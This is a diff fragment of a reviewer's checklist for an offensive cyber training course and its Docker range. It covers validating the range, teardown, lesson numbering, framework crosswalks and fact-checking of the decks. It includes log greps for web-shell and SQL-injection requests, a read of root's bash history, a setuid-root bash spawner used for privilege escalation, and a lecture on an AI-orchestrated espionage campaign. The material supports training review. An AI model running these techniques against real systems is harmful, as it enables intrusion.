+      {s:"Confirm <b>your own</b> tracks are where the lesson now says they are. The <code>:8080</code> vhost logs separately.", c:"docker exec target grep 'POST /administrator/admin.php' /var/log/apache2/administrator_access.log | tail\ndocker exec target grep 'uploads/.*\\.php?c=' /var/log/apache2/administrator_access.log | tail\ndocker exec target grep -F \"id=1'\" /var/log/apache2/access.log | tail", e:"Your upload and every web-shell request appear in <code>administrator_access.log</code>; your injection probe and sqlmap's flood are in <code>access.log</code>. Material that sends a student to <code>access.log</code> for their own shell requests would have them find nothing and conclude they left no trace: <b>Major</b>.", r:"range/target/conf/apache-config.conf · docs/Instructor Workbook.html §7"},
+      {s:"Confirm the <b>seeded earlier intrusion</b> is present and that the material does not pass it off as the student's own work.", c:"docker exec target grep 'debug=' /var/log/apache2/access.log\ndocker exec target cat /root/.bash_history\ndocker exec target cat /root/.bashrc | tail -3", e:"A request from <code>10.10.10.66</code>, a short command history, and a note in the shell config: all planted by <code>start.sh</code> on every container start, and none of them created by anyone in the room. The lesson's point is telling the two apart; check the material says so plainly.", r:"range/target/start.sh · docs/Course Overview.html §3 lesson 3.5"},
+]
+},
+{
+k:"range", t:"T9 · Live-fire profile and one clean timed run",
+m:"The LFX profile is the Day-5 configuration. It must be provably different from training and equally winnable.",
+items:[
+      {s:"Tear the training range down cleanly, bring up the live-fire profile, and run the probe against it.", c:"./setup.sh down\n./setup.sh lfx\n./setup.sh check", e:"<b>0 FAIL in both layers.</b> The probe is profile-agnostic: it asserts the <code>__FLAGn__</code> placeholders are gone, not that any particular string is present, so it must pass identically on both profiles."},
+      {s:"Confirm all six flags are the intel-style LFX strings and that no training value survives anywhere reachable.", c:"curl -s http://target/ | grep -o '<!--.*-->'\ndocker exec target env | grep ^FLAG\ndocker exec target grep -rl 'OTR-[1-6]{' / 2>/dev/null | head", e:"Six intel strings (<code>GRID:…</code>, <code>C2-PORTAL//…</code> and so on); no <code>OTR-N{…}</code> value anywhere a student could reach."},
+      {s:"Confirm the profile switch required no source edit, as the README claims.", c:"grep -rn '__FLAG' range/target/ | head\ndocker exec target env | grep ^FLAG", e:"Shipped sources still hold the placeholders; the live values exist only in the container environment, injected from <code>range/docker-compose.lfx.yml</code>. Switching profiles is a pure configuration change. There is no <code>.git</code> here, so confirm this by inspection rather than by a clean working tree."},
+      {s:"<b>The headline validation.</b> Set a 3 h 30 m timer, close the workbooks, and work all six objectives on the live-fire instance with no hints, as a student does on Day 5. Record the flag and elapsed time for each.", c:"# from the Student Workbook capture sheets and the LFX mission card only", e:"All six recovered inside the window. Record each objective against its planning time: recon 20 m, web enum 20 m, SQLi 45 m, crack 30 m, foothold 45 m, privesc 30 m (Instructor Workbook §11.1). Objectives 5 and 6 are the two the week converges on; if either stalls, note exactly where."},
+      {s:"Stop the timer and judge the window.", e:"Compare your total against the 3 h 30 m capture window and the 3 h 10 m of planning time. You are an experienced reviewer, not the target student. If <i>you</i> needed most of the window, say so, because a first-week operator under field conditions will need more. This judgement is the line your report turns on."},
+]
+},
+{
+k:"range", t:"T10 · Resilience and teardown",
+m:"A class runs this range many times. It has to survive being reset by a stressed instructor between periods.",
+items:[
+      {s:"Reset after a full compromise and confirm the range returns to a clean, winnable state, with the same profile <b>and</b> the same number of console boxes.", c:"./setup.sh reset\ncat range/.otr_profile\ndocker ps --format '{{.Names}}' | grep console\n./setup.sh check", e:"0 FAIL. Your uploaded shell and any root-owned artifacts are <b>gone</b>, the database has reseeded, the profile that was live is the profile that comes back, and the console-box count matches what was running."},
+      {s:"Full teardown and cold rebuild, the flow an instructor uses between class days.", c:"./setup.sh down\ndocker ps -a | grep -E 'target|console'   # expect nothing\n./setup.sh\n./setup.sh check", e:"No orphaned containers, networks or volumes; the second build is fast (cached); the check still returns 0 FAIL. Confirm no student data, flag or uploaded file persists on the host between runs."},
+      {s:"Failure-mode test: occupy port 80, then run <code>./setup.sh</code> and judge the error message.", c:"sudo python3 -m http.server 80 &\n./setup.sh ; echo \"exit=$?\"\nsudo kill %1", e:"The failure is actionable for a non-expert instructor. The README's fix (edit <code>WEB1_PORT</code>/<code>WEB2_PORT</code>) should be discoverable from the error itself. Then set a non-default port pair and re-run <code>./setup.sh check</code>: the probe reads the same variables, so it must test the ports actually published."},
+      {s:"Restart resilience: restart the Docker engine, or reboot the host, and confirm the range comes back usable.", c:"# restart Docker Desktop / OrbStack / colima, then:\ndocker ps\n./setup.sh check", e:"Console boxes return on their own (<code>--restart unless-stopped</code>). If the target needs a manual bring-up, say so. An instructor will hit this after a lunch-break sleep."},
+      {s:"Final teardown. Confirm the host is left clean.", c:"./setup.sh down\ndocker ps -a ; docker network ls | grep otr ; docker volume ls", e:"Nothing left running, no <code>otr_net</code>, no orphaned volumes. Note any image left behind and its size, because an instructor has to carry or clear it."},
+]
+}
+]
+},
+
+{
+n:1, label:"Day 1", title:"The Course Overview", theme:"Scope, handling, and the Program of Instruction end to end",
+meta:"Establish what you were given · read the Course Overview in full · judge the Day-1 gate and the qualification claim",
+sections:[
+{
+k:"review", t:"E1A · Scope and handling",
+m:"Establish what you were given, what version it is, and how it must be handled.",
+items:[
+      {s:"Confirm your review authority in writing: engagement letter or tasking, NDA, and the handling caveat that this is proprietary Deep Eyes material for internal training use.", e:"You can state, in one sentence, what you are authorized to review and what you may retain afterwards."},
+      {s:"Take a full inventory of what you received and record it in the header block above.", c:"cd \"Cyber Warfare Operator Basic Course\"\nls -la\nls docs/ docs/media/ slides/ range/", e:"Expect: <b>README.md, LICENSE, setup.sh</b>, plus <code>.gitignore</code> and <code>.gitattributes</code>; <b>docs/</b> with Course Overview, Instructor Workbook and Student Workbook, each a self-contained .html, alongside <b>docs/media/</b> holding the two SVG diagrams those exports inline, the brand sheet, the logos and the course poster, and this checklist; <b>slides/</b> with <b>23</b> .pptx decks; <b>range/</b> with range.conf, three compose files, target/, console/. There is no <code>.git</code>. Confirm every directory and file the README references is actually present, and record any gap as a finding together with the later steps it blocks."},
+      {s:"Write your review baseline, so every finding you raise is anchored to a known issue of the package.", c:"ls -l README.md setup.sh\nls -lR docs/ range/ | head -60\ngit log -1 --oneline 2>/dev/null || echo 'no git history in this copy'", e:"There is no <code>.git</code> in this package. That is deliberate. Record the newest file date across <code>docs/</code>, <code>range/</code> and <code>setup.sh</code>, together with the version block (<b>CWOBC · v1.1 · July 2026</b>). That is your baseline. The revision history lives in the repository's commit log rather than in the package."},
+      {s:"Read <code>LICENSE</code> and the README &quot;Security and handling&quot; section. Note whether the handling rules are strong enough for the audiences the course will actually reach.", r:"README.md · LICENSE"},
+]
+},
+{
+k:"review", t:"E1B · The Course Overview, front to back",
+m:"Read the POI as a program document: is it internally consistent, and does it describe a course that can be delivered?",
+items:[
+      {s:"Read the Course Overview front matter end to end: Document Control, Foreword, §1 About This Course, §2 The Week at a Glance.", e:"You should be able to restate the mission, the audience (no prior cyber background), the 4+1 day structure, the six-objective range model and the gated Day-1 law block without re-reading. Document Control shows <b>CWOBC · v1.1 · July 2026</b> as current with v1.0 marked superseded, and says all three documents carry that same block.", r:"docs/Course Overview.html §§1–2"},
+      {s:"Confirm the lesson numbering is internally consistent and complete. A lesson number is <i>day.period</i>, so the set is 1.1–1.6, 2.1, 2.2, 2.4–2.6, 3.1–3.6, 4.1–4.6. That is 23 lessons with one deliberate gap at 2.3, because lesson 2.2 is a double period running Day 2 periods 2 and 3.", c:"ls slides/*.pptx | wc -l\nls slides/\ngrep -nE '^#### [0-9]\\.[0-9]' \"docs/Course Overview.html\"\ngrep -rn '2\\.3' docs/*.html", e:"<b>23</b> lessons in POI §3, agreeing with the §2 grid, Annex A, and 23 <code>.pptx</code> files carrying the same numbers. The only mentions of &quot;2.3&quot; anywhere are statements that it deliberately does not exist. Every lesson number cited in the Course Overview has a matching deck and vice versa; Annex A maps every directed and supporting topic to a lesson that exists; Day 4 claims no lab anywhere. Lesson numbers are the schedule, so a number that appears in one document and not another misroutes an instructor: a mismatch between documents is a <b>Blocker</b>, an orphan or missing deck a <b>Major</b>.", r:"docs/Course Overview.html §2, §3 and Annex A · slides/"},
+      {s:"Check the Course Overview's own Annex A topic-coverage table against §3: every directed and supporting topic maps to a lesson that exists, and the five practical labs are listed at 1.3, 1.5, 2.2 (two objectives), 2.5 and 3.2 with the optional reflection at 3.5.", r:"docs/Course Overview.html Annex A"},
+      {s:"Check document control: <b>CWOBC · v1.1 · July 2026</b> as the current issue, v1.0 June 2026 recorded as superseded, the same version block on all three documents, and a working change-submission route to the Course Director.", e:"A reviewer or instructor knows exactly which issue they hold and how to submit a change. The Course Overview states that if the three documents disagree the set is out of step. Confirm they do not disagree.", r:"docs/Course Overview.html Document Control · docs/Instructor Workbook.html and docs/Student Workbook.html front matter"},
+]
+},
+{
+k:"review", t:"E1C · Day 1 and the ROE gate",
+m:"The gate is the one control the course actually enforces. Read it hard.",
+items:[
+      {s:"Review Course Overview §3 Day 1, lessons 1.1 Know Your History, 1.4 Build the Target Picture (OSINT) and 1.6 Know Your Tools. Check factual accuracy of the historical claims (Morris worm 1988, Estonia 2007, Stuxnet 2010, Vault7 2017).", e:"Dates, actors and attributions are accurate and appropriately hedged where attribution is contested.", r:"docs/Course Overview.html §3, Day 1"},
+      {s:"Review lesson 1.2 Know the Rules: Law, Authority and ROE, together with POI §1.4 Conduct and Authority and Annex B. This is the legal spine of the course. Read it hardest.", e:"&quot;Never engage a system without orders and written authorization&quot; is unambiguous; the Title 10 / Title 50 authorities point is pitched at awareness level and tells the operator who confirms which applies; LOAC application to cyber is stated correctly; the classified-material caveat (§1.5) is clear; and the training-awareness disclaimer is present.", r:"docs/Course Overview.html §1.4 · §3 lesson 1.2 · Annex B"},
+      {s:"Judge whether the Day-1 gate is enforceable <b>as written</b>, and whether the 1.2 material can actually deliver it in one period. Open <code>slides/1.2 Know the Rules - Law, Authority and ROE.pptx</code> beside Instructor Workbook §3.", e:"The 1.2 material carries the range in-scope / out-of-scope list, the four LOAC principles (military necessity, distinction, proportionality, humanity), the Title 10 / Title 50 authorities point, the training-not-legal-advice disclaimer, and a closing action in which students sign the acknowledgment and <b>only then</b> receive console-box credentials. The gate is enforceable because it is a physical hand-off of credentials at the end of period 2, before the first lab at period 3. It is not an exhortation an instructor running late can quietly skip. Check the deck as well as the documents. If the block cannot carry all of that in 50 minutes of instruction, say what you would cut. A gate that cannot be enforced as written is a <b>Blocker</b>.", r:"docs/Instructor Workbook.html §3 · docs/Course Overview.html §1.4 and §3 lesson 1.2 · slides/1.2"},
+]
+},
+{
+k:"review", t:"E1D · The claim the course makes",
+m:"One judgement, and it belongs to a reviewer rather than to the author.",
+items:[
+      {s:"Confirm the objective numbering is one consistent scheme. Course Overview §4 &quot;What Each Objective Teaches (Quick Reference)&quot; numbers the objectives 1–6 with the optional defender reflection listed separately, matching the numbering used in the README, Instructor Workbook §2, §6 and §8, and the Student Workbook capture sheets.", e:"No &quot;lab N&quot; numbering appears in any document or deck, and the §4 heading anchor and the table-of-contents link agree.", r:"docs/Course Overview.html §4"},
+      {s:"Assess whether the course's qualification claim is proportionate to what one week and six web-application objectives actually demonstrate. The POI says the course &quot;qualifies entry-level personnel to execute a complete authorized web-application breach … and to apply that attack cycle on-objective during tactical field operations.&quot;", e:"This is a scope-of-claim judgement. State plainly whether the POI over-claims, and what wording you would recommend instead. Weigh it against the scope limits the course does state: single host, no pivoting, no SSTI or binary exploitation.", r:"docs/Course Overview.html §1.1 · docs/Instructor Workbook.html preamble and §2"},
+]
+},
+{
+k:"admin", t:"E1E · End of Day 1",
+m:"Close the loop while it is fresh.",
+items:[
+      {s:"Record every Day 1 finding above with a severity. Do not carry unrecorded observations into Day 2."},
+]
+}
+]
+},
+
+{
+n:2, label:"Day 2", title:"The Instructor Workbook", theme:"Everything an instructor is handed, checked against what you ran",
+meta:"Read the workbook end to end · confirm every walkthrough command matches the range · audit the hints, the planning times and the crosswalk",
+sections:[
+{
+k:"review", t:"E2A · The Day-1 gate block and the hints",
+m:"Instructor Workbook §3 and §6, the two places an instructor improvises if the text is thin.",
+items:[
+      {s:"Review the Instructor Workbook §3 &quot;Day-1 gate: Authorities, Law and ROE&quot; including the seven gate questions. Confirm a student cannot touch the range before completing it and signing the acknowledgment.", e:"The gate is stated as a hard prerequisite, not a suggestion, and the discussion questions draw out judgement rather than recall.", r:"docs/Instructor Workbook.html §3"},
+      {s:"Check the published hints in Instructor Workbook §6: one nudge per objective, all six. Each must be a nudge, not the answer, and must be enough for a beginner who has stalled. Confirm the hints are stated as instructor-held, issued on request during the daily labs, and withheld entirely during the Day-5 exercise.", e:"Six hints, one per objective, consistent with what you were able to do on the range. A hint that gives the command verbatim removes the objective; a hint that assumes knowledge the lesson has not yet taught is useless to the target student. Note either.", r:"docs/Instructor Workbook.html §6 · docs/Course Overview.html §1.2"},
+]
+},
+{
+k:"review", t:"E2B · The solution walkthrough",
+m:"§7 against the technical pass you have already completed. Every command, path, port and tool name must match what you ran.",
+items:[
+      {s:"Read Instructor Workbook §7 OBJ 3–5 solution walkthroughs and confirm every command you just ran is reproduced correctly, including the localhost/target caveat.", r:"docs/Instructor Workbook.html §7"},
+      {s:"Confirm every document describes the artifact that actually ships. The privilege-escalation source is <code>range/target/src/suid-helper.c</code>, the flag sources are <code>range/target/flags/</code>, and the <code>:8080</code> web root is <code>range/target/adminhost/</code>.", c:"ls range/target/src/ range/target/flags/ range/target/adminhost/\ngrep -rn 'suid-helper' README.md docs/*.html range/target/Dockerfile", e:"Every reference resolves; no document, Dockerfile or deck points at a path that does not exist, and nothing advertises a &quot;planted rootkit&quot;. The artifact is a short setuid-root shell spawner. Instructor Workbook §7 OBJ 6 describes it as <code>setgid(0); setuid(0); execl(\"/bin/bash\", …)</code>; open the source and confirm the description matches line for line.", r:"README &quot;Security and handling&quot; · docs/Instructor Workbook.html §7 OBJ 6 · range/target/src/suid-helper.c"},
+      {s:"Check the <code>localhost</code> vs <code>target</code> convention throughout Day 1 material. The Instructor Workbook warns this is the most common student mistake. Confirm student-facing text uses <code>target</code> everywhere and instructor text is explicitly marked as run-from-host.", e:"No student-facing command says <code>localhost</code>.", r:"docs/Instructor Workbook.html §4 callout"},
+]
+},
+{
+k:"review", t:"E2C · Planning times and checks on learning",
+m:"§11. Planning data and teaching prompts. Confirm neither has drifted into being a standard a student must hit.",
+items:[
+      {s:"Audit the <b>planning times</b> (Instructor Workbook §11.1) and the <b>checks on learning</b> (§11.2).", e:"The arithmetic holds: 20+20+45+30+45+30 = 190 min = <b>3 h 10 m</b>; 45+30 = 75 min across Objectives 3 and 4, which is why 2.2 is a double period; and the 3 h 30 m Day-5 capture window sits inside a 4 h 30 m on-site block per POI §5.6. Neither §11.1 nor §11.2 reads as a bar a student must clear: §11.1 states plainly that these are planning figures, not a bar anyone has to clear, and §11.2 is a teaching prompt. For §11.2, sort the twelve questions into recall versus transfer and name the ones a student could answer correctly from the walkthrough without understanding it. That, not their existence, is what tells you whether they work.", r:"docs/Instructor Workbook.html §11.1 and §11.2 · docs/Course Overview.html §5.6"},
+      {s:"Apply the §11.1 arithmetic to the labs that were <i>not</i> made double periods. Objective 5 (lesson 2.5) carries a 45-minute unassisted planning time inside a single 50-minute instruction block, and Objective 6 (lesson 3.2) carries 30 minutes in the same 50. Objectives 3 and 4 got a double period for exactly this reason.", e:"Instructor Workbook §11.1 says instructor-led labs run faster than the unassisted figures because the class works each objective together, and singles out 2.5 as the tightest fit on the schedule. Judge whether that is enough margin, and say where an instructor would find that caveat when planning: it is one sentence in §11.1 and is not repeated in the POI lesson, in the §2 grid, or in the lab write-up an instructor plans from. If 2.5 cannot land in its period for the target student, say what you would move.", r:"docs/Instructor Workbook.html §11.1 · docs/Course Overview.html §2 and §3 lessons 2.5, 3.2"},
+]
+},
+{
+k:"review", t:"E2D · The framework crosswalk",
+m:"§12. Verify the mappings the course prints against their primary sources.",
+items:[
+      {s:"Verify every MITRE ATT&CK technique ID in §12 against attack.mitre.org: T1595, T1592, T1046, T1595.003, T1190, T1110.002, T1078, T1505.003, T1059.004, T1548.001, T1068, T1546.004.", e:"Every ID exists and its name matches what the table claims, against the Enterprise version §12 cites. Deprecated or renamed IDs are a Minor finding. Confirm the IDs also appear on the objective slides, as §12 instructs. A crosswalk students never see is not taught.", r:"docs/Instructor Workbook.html §12"},
+      {s:"Verify the CWE mappings: CWE-615, 425, 89, 916, 521, 434, 250, 732.", e:"Each number matches the described weakness. Objective 1 maps to CWE-615 (Sensitive Information in Source Code Comments) rather than to CWE-200, because MITRE marks CWE-200 <b>Discouraged</b> for mapping. Information exposure is an impact, not a root cause. Confirm that reasoning holds, that CWE-615 is the right fit for a flag left in an HTML comment, and that CWE-200 appears nowhere in the package.", r:"docs/Instructor Workbook.html §12"},
+      {s:"Verify the OWASP mappings against the <b>Top 10:2025</b> edition, which is the edition §12 cites: A01 Broken Access Control, A02 Security Misconfiguration, A04 Cryptographic Failures, A05 Injection, A06 Insecure Design, A07 Authentication Failures.", e:"Each category number matches the 2025 list and the objective it is attached to. Watch the transposition §12 itself warns about (Security Misconfiguration moved to A02 and Injection to A05) and confirm no numbering from the superseded edition survives on a slide, in the POI or in either workbook.", r:"docs/Instructor Workbook.html §12"},
+]
+},
+{
+k:"review", t:"E2E · Field delivery and remediation guidance",
+m:"§13, and the defensive half of every lab.",
+items:[
+      {s:"Confirm Instructor Workbook §13 describes <b>field delivery</b> consistently with POI §5, and that its field-setup block is actually executable: host stood up at the site, isolation confirmed before ENDEX authority passes, <code>./setup.sh check</code> re-run after transport with all 39 assertions green before the first team arrives, hot spare held, power planned for the full 4 h 30 m block.", e:"Walk the Instructor Workbook §13 setup steps physically if you can. A first-time instructor should be able to stand the range up at a field site from that text alone, including the offline image path you tested in T2, since the build needs internet the site may not have.", r:"docs/Course Overview.html §5 · docs/Instructor Workbook.html §13"},
+      {s:"Verify the remediation guidance in each lab (parameterized queries, strong password hashing, upload validation, no execution in upload directories) is technically correct, because students are taught these as the defensive fix.", e:"Advice is current and would actually stop the attack demonstrated."},
+]
+},
+{
+k:"admin", t:"E2F · End of Day 2",
+m:"Record every finding with a severity before moving on.",
+items:[
+      {s:"Record all Day 2 findings with severity. Leave the range running."},
+]
+}
+]
+},
+
+{
+n:3, label:"Day 3", title:"The Student Workbook and the Day 1–2 decks", theme:"What the student actually holds, and the first eleven decks",
+meta:"Read the Student Workbook as a beginner would · check decks 1.1–1.6 and 2.1–2.6 against their lessons",
+sections:[
+{
+k:"review", t:"E3A · The Student Workbook",
+m:"The only document a student holds all week. Judge it as a beginner with no cyber background.",
+items:[
+      {s:"Review the Student Workbook ROE acknowledgment page. Confirm it is signable, dated, and unambiguous about scope and out-of-scope systems, and that it carries an instructor countersignature line for the credential issue.", r:"docs/Student Workbook.html (&quot;Rules of Engagement: read, then sign&quot;)"},
+      {s:"Check the Student Workbook Quick Reference and OBJ 1–2 capture sheets: are the blanks sufficient to record what the instructor will later judge from (the technique, the evidence, the flag) and to let the operator answer &quot;why did that work?&quot; a day later in their own words?", e:"Nothing is computed from these sheets, so they are not a mark sheet; they are the operator's working, and the material the understanding checks are asked against. A sheet that captures only the flag leaves the two harder questions with nothing to stand on.", r:"docs/Student Workbook.html (Quick reference, OBJ 1–2) · docs/Instructor Workbook.html §11.2"},
+      {s:"Read Student Workbook capture sheets OBJ 3, 4 and 5 and confirm each one records what the instructor judges from (the technique used, the evidence, the flag) and leaves the operator room to write why it worked.", e:"The sheets are how a student shows their working, and the &quot;why it worked&quot; line is the part that matters. A capture sheet with no room for reasoning gives the operator nothing to answer the understanding checks from, and gives the instructor nothing to write a note against.", r:"docs/Student Workbook.html · docs/Instructor Workbook.html §11.2 checks on learning"},
+      {s:"Review the LFX mission card (Operation BLACKVAULT) in the Student Workbook: SITUATION / MISSION / OBJECTIVES / ROE, and confirm it fits on one page and carries the ROE."},
+      {s:"Confirm the casualty inject is not given away in anything a student reads. It is designed to land cold: students know an exercise carries injects and that either operator may have to finish alone, and no more than that.", c:"grep -rIn -i 'casualt' docs/\"Student Workbook.html\" docs/\"Course Overview.html\"\n# and the decks, body and notes:\npython3 - <<'EOF'\nimport glob\nfrom pptx import Presentation\nfor f in sorted(glob.glob('slides/*.pptx')):\n    for n,s in enumerate(Presentation(f).slides,1):\n        t=' '.join(sh.text_frame.text for sh in s.shapes if sh.has_text_frame)\n        if s.has_notes_slide: t+=' '+s.notes_slide.notes_text_frame.text\n        if 'casualt' in t.lower(): print(f,n)\nEOF", e:"The Student Workbook mission card says <b>nothing</b> about a casualty. It says to expect injects and to be ready to carry the mission alone. In the Course Overview the only mentions are §5.5 (the inject itself), §5.7 (the turn-in, which happens afterwards) and §6.3 (logistics). No deck slide or speaker note names it, because an instructor reading notes aloud would give it away. Any student-facing mention is a <b>Major</b> finding: the inject only tests handover if it is a surprise.", r:"docs/Course Overview.html §5.5 · docs/Student Workbook.html (mission card)"},
+]
+},
+{
+k:"review", t:"E3B · The operator report",
+m:"The course's one written deliverable. Complete it yourself before you judge the template.",
+items:[
+      {s:"Complete the Operator Report yourself, using the Student Workbook template, then read it the way Instructor Workbook §11.3 tells an instructor to: is there enough here for someone else to act on (findings, evidence, and a remediation that would actually work)? It is read and talked through, not marked. Note anything the template fails to prompt for.", e:"Judge it as the only written product the course requires of a student: would a beginner five days in be able to fill this in unaided, and would a reader be able to act on the result?", r:"docs/Instructor Workbook.html §11.3 · docs/Student Workbook.html (Operator Report)"},
+]
+},
+{
+k:"review", t:"E3C · Day 1 lessons and decks",
+m:"Lessons 1.3 and 1.5 against what you ran, then all six Day-1 decks.",
+items:[
+      {s:"Read the lesson 1.3 and 1.5 lab write-ups against what you just did on the range. Every command, path, port and flag format must match reality.", e:"Any command in the student material that does not run verbatim on the console box is a <b>Major</b> finding."},
+      {s:"Open slide decks 1.1–1.6. Check each deck against its lesson: bottom line, learning objectives, and that content fits 50 minutes of delivery.", e:"Each lab deck's learning-objective slide states the POI's objectives for that lesson and no others. No deck is so dense it cannot be delivered in the period. The 1.1 history deck is the one the POI itself flags as densest. Check its compression notes exist."},
+]
+},
+{
+k:"review", t:"E3D · Day 2 lessons and decks",
+m:"The double period is the structural risk here.",
+items:[
+      {s:"Review lessons 2.1 Know the Threat, 2.4 Cyber in Special Operations and 2.6 Hold Access, Stay Hidden. Check the factual claims (SolarWinds, EternalBlue/WannaCry, Hive/Vault7) and their framing.", e:"Note the deliberate scope limit in 2.1's instructor notes: real intrusions move laterally, this single-host range stops short of that, and pivoting is out of scope. Confirm no later lesson quietly promises pivoting.", r:"docs/Course Overview.html §3, Day 2"},
+      {s:"Read the lesson 2.2 write-up and its deck against the double period. One lesson carries two objectives across 110 minutes of instruction. Confirm it is structured so an instructor can land Objective 3 in the first period and Objective 4 in the second, and check the deck the same way.", e:"The lesson header states the double period explicitly (Day 2, periods 2–3, 110 min instruction plus 10 min questions) and justifies it against the 75 minutes of combined unassisted planning time (SQLi 45 m + crack 30 m, Instructor Workbook §11.1). There is an obvious break point between the two objectives, in the write-up and on the deck.", r:"docs/Course Overview.html §3 lesson 2.2 · docs/Instructor Workbook.html §11.1 · slides/2.2 Break the Database - SQL Injection and Password Cracking (Objectives 3-4).pptx"},
+      {s:"Open slide decks 2.1, 2.2 and 2.4–2.6 and check them against the lessons.", e:"There is no deck numbered 2.3 and there should not be. That period is the second half of the 2.2 double block."},
+]
+},
+{
+k:"review", t:"E3E · Language and audience",
+m:"The course promises to define every term at first use. Test that promise.",
+items:[
+      {s:"Language and audience check across all Day 1 material: every term is defined at first use, and no undefined jargon reaches a student who has never used a command line.", e:"Flag specific undefined terms with the line where they first appear."},
+]
+},
+{
+k:"admin", t:"E3F · End of Day 3",
+m:"Record every finding with a severity before moving on.",
+items:[
+      {s:"Record all Day 3 findings with severity."},
+]
+}
+]
+},
+
+{
+n:4, label:"Day 4", title:"The Day 3–4 decks and currency", theme:"Twelve decks, and the most perishable content in the course",
+meta:"Check decks 3.1–3.6 and 4.1–4.6 · fact-check every date, figure and named incident against current open sources",
+sections:[
+{
+k:"review", t:"E4A · Day 3 lessons and decks",
+m:"Lessons 3.1–3.6, including the two that need the most careful framing.",
+items:[
+      {s:"Review lessons 3.1 When Secrets Leak, 3.3 Malware and Covering Your Tracks, 3.4 Defend the Network and 3.6 Attacks That Break Things. Check factual accuracy (Snowden 2013, Shadow Brokers, WannaCry/NotPetya, Stuxnet, Ukraine grid).", e:"Pay particular attention to NotPetya: its initial vector was a compromised M.E.Doc accounting-software update, and EternalBlue was how it spread <i>inside</i> networks, not how it got in. The instructor note makes that the teaching point. Confirm the deck says the same thing and that no slide presents EternalBlue as the initial vector.", r:"docs/Course Overview.html §3, Day 3"},
+      {s:"Read lesson 3.3 with care: it teaches anti-forensics. Confirm it is framed as awareness and OPSEC within authorized operations, and never as evidence destruction.", e:"No instruction that would be improper if a student applied it outside the range."},
+      {s:"Re-read POI §1.5 Handling of Disclosed Material against Day 3's content. Confirm the &quot;open sources only, do not correlate against classified&quot; instruction is repeated where students actually encounter the leaked-material lessons, not only in the front matter.", e:"The instruction appears where students meet the leaked-material lessons (3.1, and the Vault7 material at 1.6 and 2.6), not only in POI §1.5. If it appears only in the front matter, say so and name the lesson it should be repeated in.", r:"docs/Course Overview.html §1.5 · §3 lessons 1.6, 2.6, 3.1"},
+      {s:"Review lesson 3.2 against the privesc you just performed. Every command, path and tool name must match.", e:"Every command, path, port and tool name in lesson 3.2 runs verbatim on the console box and the target, exactly as you ran it. Any that does not is a <b>Major</b> finding.", r:"docs/Course Overview.html §3 lesson 3.2 · docs/Instructor Workbook.html §7 OBJ 6"},
+      {s:"Review lesson 3.5 (optional log analysis) against the artifacts you found in T8. If an artifact the lesson expects is missing on a fresh range, the optional lab silently fails.", e:"Note whether the reflection lab still works on a <b>freshly reset</b> range where no attack has yet been run: the planted artifacts survive a reset but the students' own traces do not, and Instructor Workbook §7 tells instructors to have the class re-run one web-shell request first. Confirm that instruction is discoverable at the point of need."},
+      {s:"Confirm nothing in the package promises a defender cell on Day 5. There is none. The pressure comes from the clock and the injects. Read POI §5.4 and lesson 3.4's instructor notes against Instructor Workbook §13, and check <code>slides/3.4 Defend the Network - Blue Team.pptx</code> the same way.", e:"No slide, note or document tells students a blue cell will hunt the attacking teams on Day 5. POI §5.4 states &quot;No opposing force&quot; explicitly. Lesson 3.4's stated payoff is the AAR question: &quot;which defensive control would have stopped each step?&quot; (POI §5.7, Instructor Workbook §13), plus the optional 3.5 lab. A blue-cell promise anywhere is a <b>Blocker</b>: it commits the course to an exercise element that does not exist and that no one is resourced to run.", r:"docs/Course Overview.html §3 lesson 3.4, §5.4 and §5.7 · docs/Instructor Workbook.html §13"},
+]
+},
+{
+k:"review", t:"E4B · Currency of the Day 4 lectures",
+m:"Day 4 is lecture only and carries the content that goes stale fastest.",
+items:[
+      {s:"Review lesson 4.1 AI in Cyber Warfare. The central claim must be quoted precisely: AI executed an estimated <b>80–90% of tactical operations</b> in the GTG-1002 campaign (not 80–90% of &quot;the work&quot;), with 4–6 human decision points per campaign.", e:"The figure is attributed (Anthropic, &quot;Disrupting the first reported AI-orchestrated cyber espionage campaign&quot;, 13 November 2025, cited in Annex D), scoped to tactical operations, and carried with its caveat: a vendor claim, no published indicators of compromise, the model overstating findings, and researchers publicly disputing the number. An unsourced or over-broad restatement on a slide is a <b>Major</b> finding. The lesson's own instructor note demands the separation.", r:"docs/Course Overview.html §3 lesson 4.1 · Annex D"},
+      {s:"Review lesson 4.2 Exploit the Human (Social Engineering), Day 4 period 2. Verify the statistics and the ethical limits.", e:"The initial-access figures are the 2026 Verizon DBIR's: exploitation of vulnerabilities <b>31%</b>, ahead of phishing <b>16%</b> and credential abuse <b>13%</b>, with credential abuse featuring in 39% of breaches. Check the numbers and the DBIR citation in Annex D. Then read the ethical limits hard, because this is where a training course can drift into real-world harm: no student is licensed to social-engineer a real person, staff member or bystander at any point, and any human targeting on Day 5 is scripted and instructor-controlled.", r:"docs/Course Overview.html §3 lesson 4.2 · Annex D · slides/4.2 Exploit the Human - Social Engineering.pptx"},
+      {s:"Review lesson 4.3 Drones and Electronic Warfare for currency and for correct handling of the Ukraine material.", r:"docs/Course Overview.html §3 lesson 4.3"},
+      {s:"Review lesson 4.4 Quantum. Verify the NIST post-quantum claim against nist.gov (FIPS 203, 204 and 205 finalized August 2024, HQC selected March 2025 as a backup KEM, FIPS 206 still in development) and confirm nothing newer supersedes what the deck teaches.", e:"&quot;Steal now, read later&quot; is framed as the risk that matters today; the hype is cut, as the instructor note requires.", r:"docs/Course Overview.html §3 lesson 4.4 · Annex D"},
+      {s:"Review lessons 4.5 Move to the Objective (Tactical Movement) and 4.6 Get Physical (On-Site Access). These are the highest-risk lectures for a cyber audience. Confirm the safety and authorization framing is explicit and repeated.", e:"Cyber operators support, and do not lead, the clearance. On-site access always requires written authorization, stated without hedging.", r:"docs/Course Overview.html §3 lessons 4.5–4.6"},
+      {s:"Open slide decks 4.1–4.6 and check them against the lessons. Pay particular attention to any statistic that appears on a slide but not in the POI.", e:"Six Day-4 decks, numbered 4.1 through 4.6, matching the §2 grid and Annex A."},
+]
+},
+{
+k:"review", t:"E4C · Every number in the course",
+m:"One sweep across everything, not just Day 4.",
+items:[
+      {s:"Confirm every date, figure and named incident used anywhere in the course is either accurate or attributed. Log each one you could not verify.", e:"Produce a short list of unverifiable claims for the Course Director rather than a general comment."},
+]
+},
+{
+k:"admin", t:"E4D · End of Day 4",
+m:"Record every finding with a severity before moving on.",
+items:[
+      {s:"Record all Day 4 findings with severity."},
+]
+}
+]
+},
+
+{
+n:5, label:"Day 5", title:"Consistency, the field exercise, and out-brief", theme:"The whole package read side by side, then the report",
+meta:"Cross-document consistency · the Day-5 exercise plan, safety and security posture · consolidate and out-brief",
+sections:[
